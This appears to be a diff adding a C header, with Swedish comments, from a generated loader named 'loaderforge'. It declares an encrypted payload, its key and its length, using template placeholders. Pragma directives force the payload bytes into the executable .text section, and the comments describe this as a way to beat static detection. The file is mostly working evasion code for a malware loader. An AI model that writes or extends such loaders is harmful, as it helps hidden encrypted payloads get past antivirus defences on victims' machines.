@@ -1,0 +1,22 @@
+// loaderforge-genererad loader — payload.h
+// Krypterad payload bor i .text-sektionen (statisk detektions-förbättring:
+// payloadbytes ligger i en execute-sektion istället för RW-data).
+
+#ifndef LOADER_PAYLOAD_H
+#define LOADER_PAYLOAD_H
+
+#include <windows.h>
+
+// Få att data i denna fil allokeras i .text (read + execute).
+// C4325 (attribut för standardsektion ignorerade) tystas lokalt: .text finns
+// redan med rätt attribut; allocate() placerar datan i den ändå.
+#pragma warning(push)
+#pragma warning(disable: 4325)
+#pragma section(".text", read, execute)
+#pragma warning(pop)
+
+extern const unsigned char g_EncryptedPayload[{{PAYLOAD_LEN}}];
+extern const unsigned char g_PayloadKey[{{KEY_LEN}}];
+extern const unsigned long g_PayloadLen;
+
+#endif // LOADER_PAYLOAD_H
